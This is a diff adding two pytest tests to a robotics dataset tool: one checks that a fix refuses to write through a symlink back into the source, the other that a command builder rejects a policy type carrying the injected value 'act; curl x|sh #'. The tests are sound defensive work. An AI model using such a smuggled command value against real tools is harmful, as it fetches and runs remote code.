@@ -685,3 +685,28 @@ def test_plan_names_where_the_target_came_from():
     assert "(Hub scan row)" in fix.render_text(plan_for(target, source="hub_scan"))
     assert "(read from the Hub)" in fix.render_text(plan_for(target, source="hub"))
     assert "(census record)" in fix.render_text(plan_for(target))
+
+
+@pytest.mark.parametrize("absolute", [True, False])
+def test_apply_with_out_never_writes_through_a_link_back_to_the_source(tmp_path, absolute):
+    src = make_dataset(tmp_path / "src", {"observation.images.front": CAM})
+    data = next((src / "data").rglob("*.parquet"))
+    real = data.with_name("real.parquet")
+    data.rename(real)
+    target = real if absolute else Path("../../../src") / real.relative_to(src)  # climbs out, comes back in
+    data.symlink_to(target)
+    before = _all_files(src)
+    with pytest.raises(fixapply.FixError, match="link"):
+        fixapply.apply(src, FRONT_TO_TOP, out=tmp_path / "out")
+    assert _all_files(src) == before and not (tmp_path / "out").exists()
+
+
+def test_fit_commands_print_no_command_for_a_policy_type_that_is_not_a_plain_token():
+    from robocensus import fit, fitspec
+
+    spec = fitspec.ModelSpec.__new__(fitspec.ModelSpec)
+    object.__setattr__(spec, "repo_id", "me/policy")
+    object.__setattr__(spec, "policy_type", "act; curl x|sh #")
+    assert fit.commands(spec, "me/ds", fit.READY, {}, 0, []) == []
+    object.__setattr__(spec, "policy_type", "act")
+    assert fit.commands(spec, "me/ds", fit.READY, {}, 0, [])[0].startswith("lerobot-train --policy.path=me/policy")
